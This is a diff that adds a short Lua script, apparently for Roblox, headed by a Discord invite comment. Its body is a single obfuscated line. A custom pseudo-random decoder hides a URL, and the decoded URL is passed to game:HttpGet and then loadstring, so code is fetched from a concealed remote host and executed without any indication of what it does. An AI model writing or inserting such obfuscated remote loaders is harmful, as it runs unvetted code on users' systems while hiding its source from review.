@@ -1,0 +1,6 @@
+--[[
+
+discord.gg/25ms
+
+--]]
+local O,s do local J=math.floor local f=math.random local p=table.remove local N=string.char local h=0 local u=2 local b={}local F={}local W=0 local w={}for O=1,256,1 do(w)[O]=O end repeat local O=f(1,#w)local s=p(w,O);(F)[s]=N(s-1)until#w==0 local G={}local function V()if#G==0 then h=(h*21+3715893027371)%35184372088832 repeat u=(u*78)%257 until u~=1 local O=u%32 local s=(J(h/2^(13-(u-O)/32))%4294967296.0)/2^O local f=J((s%1)*4294967296.0)+J(s)local p=f%65536 local N=(f-p)/65536 local b=p%256 local F=(p-b)/256 local W=N%256 local w=(N-W)/256 G={b;F,W,w}end return table.remove(G)end local Q={}s=setmetatable({},{__index=Q;__metatable=nil})function O(s,J)local f=Q if(f)[J]then else G={}local O=F h=J%35184372088832 u=J%255+2 local p=string.len(s);(f)[J]=""local N=197 for p=1,p,1 do N=((string.byte(s,p)+V())+N)%256;(f)[J]=(f)[J]..(O)[N+1]end end return J end end;(loadstring(game:HttpGet((s)[O("'\129\146\214\210\183<U\015z\2496\250\211B\234\210]^i\"\r?K-\158\254i\175\"\133;L%DQ\023\228\016\138\0319f\177\199`:\233\004\170\145=\189Jo\148+\241#\000\209K\016\181\184?\092B8m\235Nn\228\225\192,\152\018\244.8w\130\193\144a\207\214",33265018202933)])))()
